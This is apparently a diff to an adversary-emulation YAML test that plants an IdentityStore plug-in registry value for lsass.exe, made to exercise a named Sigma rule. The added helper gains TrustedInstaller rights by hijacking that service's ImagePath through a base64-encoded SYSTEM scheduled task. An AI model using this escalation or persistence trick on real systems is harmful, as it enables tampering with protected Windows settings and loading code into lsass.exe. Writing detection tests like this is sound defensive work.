@@ -25,7 +25,7 @@ atomic_tests:
     At start-up `lsass.exe` enumerates the provider keys of `HKLM\SOFTWARE\Microsoft\IdentityStore\Providers` and loads the library named by the `ApPluginDLLPath`
     value of each provider that is enabled through `LoadParameters\Enabled`, which an attacker can use to get a library loaded into `lsass.exe`.
     The test creates a throwaway provider key with an `ApPluginDLLPath` value that names a library that does not exist and does not enable the provider, so nothing is loaded.
-    The key is removed by the cleanup command. The `IdentityStore` key is owned by TrustedInstaller and the write can be denied to administrators on some builds.
+    The key is removed by the cleanup command. The `IdentityStore` key is owned by TrustedInstaller and administrators and SYSTEM cannot write to it, so the test writes the value with `reg.exe` started by the TrustedInstaller service. A short-lived scheduled task that runs as SYSTEM sets the `ImagePath` of that service to a `cmd.exe /c reg.exe ...` command line, starts the service (it reports error 1053 because the command line is not a service) and restores the original `ImagePath` in a finally block, then the task is deleted.
     Exercises the Sigma rule "Potential Persistence Via IdentityStore Authentication Package Plug-in" (a3b3ea18-d480-428d-8738-d794ae4a6d75).
     Reference: https://www.hexacorn.com/blog/2016/09/29/beyond-good-ol-run-key-part-47/
   supported_platforms:
@@ -41,10 +41,26 @@ atomic_tests:
       default: C:\Windows\System32\AtomicTestApPlugin.dll
   executor:
     command: |
-      $key = "HKLM:\SOFTWARE\Microsoft\IdentityStore\Providers\#{provider_guid}"
-      New-Item -Path $key -Force -ErrorAction Stop | Out-Null
-      New-ItemProperty -Path $key -Name "ApPluginDLLPath" -Value "#{plugin_path}" -PropertyType String -Force -ErrorAction Stop | Out-Null
+      function Invoke-AsTrustedInstaller([string]$CmdLine) {
+        $ps = "$env:SystemRoot\System32\WindowsPowerShell\v1.0\powershell.exe"
+        $hop = '$svc = ''HKLM:\SYSTEM\CurrentControlSet\Services\TrustedInstaller''; $orig = (Get-Item $svc).GetValue(''ImagePath'', $null, ''DoNotExpandEnvironmentNames''); try { Set-ItemProperty $svc -Name ImagePath -Value ''' + $CmdLine.Replace("'", "''") + ''' -Type ExpandString; Start-Process sc.exe -ArgumentList ''start'',''TrustedInstaller'' -WindowStyle Hidden; Start-Sleep -Seconds 8 } finally { Set-ItemProperty $svc -Name ImagePath -Value $orig -Type ExpandString }'
+        $hopEnc = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($hop))
+        $action = New-ScheduledTaskAction -Execute $ps -Argument "-NoProfile -EncodedCommand $hopEnc"
+        $principal = New-ScheduledTaskPrincipal -UserId "NT AUTHORITY\SYSTEM" -LogonType ServiceAccount -RunLevel Highest
+        Register-ScheduledTask -TaskName "AtomicIdentityStore" -Action $action -Principal $principal -Force | Out-Null
+        try { Start-ScheduledTask -TaskName "AtomicIdentityStore"; Start-Sleep -Seconds 20 } finally { Unregister-ScheduledTask -TaskName "AtomicIdentityStore" -Confirm:$false -ErrorAction Ignore }
+      }
+      Invoke-AsTrustedInstaller 'cmd.exe /c reg.exe add "HKLM\SOFTWARE\Microsoft\IdentityStore\Providers\#{provider_guid}" /v ApPluginDLLPath /t REG_SZ /d "#{plugin_path}" /f'
     cleanup_command: |
-      Remove-Item -Path "HKLM:\SOFTWARE\Microsoft\IdentityStore\Providers\#{provider_guid}" -Recurse -Force -ErrorAction Ignore
+      function Invoke-AsTrustedInstaller([string]$CmdLine) {
+        $ps = "$env:SystemRoot\System32\WindowsPowerShell\v1.0\powershell.exe"
+        $hop = '$svc = ''HKLM:\SYSTEM\CurrentControlSet\Services\TrustedInstaller''; $orig = (Get-Item $svc).GetValue(''ImagePath'', $null, ''DoNotExpandEnvironmentNames''); try { Set-ItemProperty $svc -Name ImagePath -Value ''' + $CmdLine.Replace("'", "''") + ''' -Type ExpandString; Start-Process sc.exe -ArgumentList ''start'',''TrustedInstaller'' -WindowStyle Hidden; Start-Sleep -Seconds 8 } finally { Set-ItemProperty $svc -Name ImagePath -Value $orig -Type ExpandString }'
+        $hopEnc = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($hop))
+        $action = New-ScheduledTaskAction -Execute $ps -Argument "-NoProfile -EncodedCommand $hopEnc"
+        $principal = New-ScheduledTaskPrincipal -UserId "NT AUTHORITY\SYSTEM" -LogonType ServiceAccount -RunLevel Highest
+        Register-ScheduledTask -TaskName "AtomicIdentityStore" -Action $action -Principal $principal -Force | Out-Null
+        try { Start-ScheduledTask -TaskName "AtomicIdentityStore"; Start-Sleep -Seconds 20 } finally { Unregister-ScheduledTask -TaskName "AtomicIdentityStore" -Confirm:$false -ErrorAction Ignore }
+      }
+      Invoke-AsTrustedInstaller 'cmd.exe /c reg.exe delete "HKLM\SOFTWARE\Microsoft\IdentityStore\Providers\#{provider_guid}" /f'
     name: powershell
     elevation_required: true
